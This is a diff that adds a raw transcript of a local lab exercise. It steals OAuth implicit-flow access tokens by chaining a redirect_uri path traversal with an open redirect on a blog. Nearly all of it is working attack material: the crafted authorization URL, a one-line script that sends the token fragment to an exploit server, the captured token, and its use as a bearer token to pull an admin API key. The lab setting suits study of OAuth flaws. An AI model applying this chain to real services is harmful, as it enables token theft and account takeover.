@@ -1,0 +1,28 @@
+﻿Stealing OAuth access tokens via an open redirect — raw transcript (local lab, verified)
+
+  blog :4400  social :4400  exploit :4400
+
+--- STEP 1: implicit flow ---
+GET /auth?...redirect_uri=http://blog.lvh.me:4400/oauth-callback&response_type=token
+-> 302 .../oauth-callback#access_token=1a508bb27126747720979c07fd936ebc (FRAGMENT)
+
+--- STEP 2: redirect_uri validation flawed ---
+redirect_uri=http://exploit.lvh.me:4400/exploit     -> 400 (blocked, whitelist)
+redirect_uri=.../oauth-callback/../post?postId=1    -> 302 (traversal accepted!)
+
+--- STEP 3: open redirect on the blog ---
+GET /post/next?path=http://example.com/x -> 302 Location: http://example.com/x
+
+--- STEP 4: the CHAIN (victim = admin) ---
+GET /auth?...redirect_uri=http://blog.lvh.me:4400/oauth-callback/../post/next?path=http://exploit.lvh.me:4400/exploit&response_type=token
+-> 302 http://blog.lvh.me:4400/post/next?path=http://exploit.lvh.me:4400/exploit#access_token=45fc499b16552bfa1acf3921ecea188d
+   (fragment rides through the blog's open redirect to the exploit server)
+exploit script: window.location = '/?'+document.location.hash.substr(1)
+-> exploit log: GET /?access_token=45fc499b16552bfa1acf3921ecea188d  [captured]
+
+--- STEP 5: use the stolen token ---
+GET /me  Authorization: Bearer 45fc499b16552bfa1acf3921ecea188d
+-> 200 {"apikey": "admin-api-key-7f3b9c", ...}
+
+--- STEP 6 ---
+POST /submit-solution answer=admin-api-key-7f3b9c -> 200 Congratulations, you solved the lab!
